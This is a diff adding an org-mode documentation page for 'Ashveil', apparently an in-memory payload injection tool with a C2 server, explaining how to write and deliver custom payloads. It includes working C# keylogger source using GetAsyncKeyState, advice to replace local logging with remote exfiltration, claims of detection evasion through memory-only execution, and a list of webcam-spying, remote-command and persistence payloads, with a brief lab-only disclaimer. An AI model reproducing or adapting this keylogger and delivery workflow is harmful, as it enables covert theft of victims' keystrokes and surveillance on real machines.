@@ -1,0 +1,139 @@
+#+TITLE: Payloads – Customizing Your Attack
+#+AUTHOR: Ashveil Project
+#+OPTIONS: toc:nil num:nil
+
+This page explains how to work with, customize, and build your own payloads for Ashveil. The payloads are a crucial part of the tool, and knowing how to modify or create them is essential for testing and learning.
+
+* 💻 What is a Payload?
+
+  A payload is a piece of code that is delivered and executed on the victim machine. In Ashveil, payloads are injected into a target process in memory (no disk write). Once executed, the payload can perform various malicious activities such as:
+
+  - Keylogging
+  - Remote command execution
+  - Data exfiltration
+  - Privilege escalation
+
+  In Ashveil, the payload is written in C# and compiled and executed *in memory*.
+
+* 🧑‍💻 Editing the Default Payload
+
+  The default payload is located in ~server.py~. It is written in C# and is designed to be compiled and executed directly in memory.
+
+  **Steps to modify the payload:**
+
+  1. Open the ~server.py~ file in a text editor.
+  2. Find the following block of code (this is the default payload):
+
+  #+BEGIN_SRC python
+  payload = """
+  // C# code to start a basic keylogger
+  """
+  #+END_SRC
+
+  3. Replace the C# code with your custom payload or modify the existing one.
+  4. Save the changes to ~server.py~.
+
+  **Example of a simple keylogger payload (C#):**
+
+  #+BEGIN_SRC csharp
+  using System;
+  using System.Runtime.InteropServices;
+  using System.IO;
+
+  public class Keylogger
+  {
+      [DllImport("user32.dll")]
+      public static extern short GetAsyncKeyState(int vKey);
+
+      public static void Main()
+      {
+          while (true)
+          {
+              for (int i = 0; i < 255; i++)
+              {
+                  if (GetAsyncKeyState(i) != 0)
+                  {
+                      File.AppendAllText("keys.txt", (char)i);
+                  }
+              }
+          }
+      }
+  }
+  #+END_SRC
+
+  *Note:* The above C# code captures keystrokes and writes them to a file named ~keys.txt~ (in real-world attacks, you'd replace this with a remote data exfiltration method).
+
+* 💡 Understanding the Payload Structure
+
+  - **Initialization**: In the default payload, you’ll notice we begin by importing necessary libraries (e.g., ~user32.dll~ for keylogging).
+  - **Loop**: The payload enters an infinite loop, constantly checking for keypresses using ~GetAsyncKeyState~.
+  - **Action**: When a key is pressed, it’s appended to a file or can be transmitted to a remote server (this depends on how you modify it).
+  - **Memory Execution**: The keylogger runs entirely in memory without touching the disk, which makes it harder for traditional detection systems to spot.
+
+* 🌐 Sending Custom Payloads Through C2
+
+  Once you’ve edited and compiled your payload, you can load it into the attacker’s control environment by sending it over the C2 server.
+
+  **Steps to send a new payload to the victim:**
+
+  1. Start the attacker script: ~python attacker.py~
+  2. Start the C2 server: ~python server.py~
+  3. Modify the payload and save it in the ~server.py~ file.
+  4. Once the payload is modified, the victim machine will be able to receive and execute it when it contacts the C2 server.
+
+  Example of sending a modified payload:
+
+  #+BEGIN_SRC python
+  payload = """
+  // New C# payload for different attack
+  """
+  #+END_SRC
+
+  After modifying the payload, the attacker can send the updated payload to the victim during an active session.
+
+* 🧪 Testing Your Payload
+
+  Before using your custom payload in a real-world scenario (in a controlled lab, of course), test it in an isolated environment to ensure it works as expected.
+
+  **Test environment setup:**
+  1. Use a virtual machine for both the attacker and victim.
+  2. Enable monitoring tools like Task Manager and Wireshark on the victim to track system behavior.
+  3. Verify that the payload behaves as expected (e.g., does it keylog? Does it connect back to the C2 server?).
+  
+  Test your payload on multiple OS versions and check for compatibility.
+
+* 🔐 Security Measures
+
+  While creating or modifying payloads, always consider security and ethical implications.
+
+  - Do not deploy these payloads outside of a controlled, isolated lab environment.
+  - Test only on systems you own or have explicit permission to test.
+  - Always use strong encryption for C2 communication to prevent interception or unauthorized access.
+
+* ⚙️ Example Payloads
+
+  Here are some examples of simple payloads that you can use or modify:
+
+  **Example 1: Basic Keylogger**
+  - Captures all keystrokes and stores them locally.
+
+  **Example 2: Remote Command Executor**
+  - Allows the attacker to execute commands on the victim machine remotely.
+
+  **Example 3: Webcam Spying**
+  - Takes screenshots or activates the webcam without the victim’s knowledge.
+
+  **Example 4: Persistence Payload**
+  - Ensures that the malware persists even after reboot.
+
+  Customizing and experimenting with different payloads is a great way to learn how attacks work, and you can create payloads for different use cases or test scenarios.
+
+* 🛠️ Conclusion
+
+  Ashveil is a powerful tool that demonstrates how payloads can be injected and executed in memory to evade detection. Modifying and customizing payloads is a critical skill for ethical hacking and red teaming.
+
+  By understanding the inner workings of these payloads, you gain deeper insights into how advanced malware operates and how it can be detected and mitigated.
+
+  For more information on C2 communication and other attack strategies, continue to explore the rest of the documentation.
+
+  Next, visit [[./How-It-Works.org][How It Works]] to see the entire attack in action.
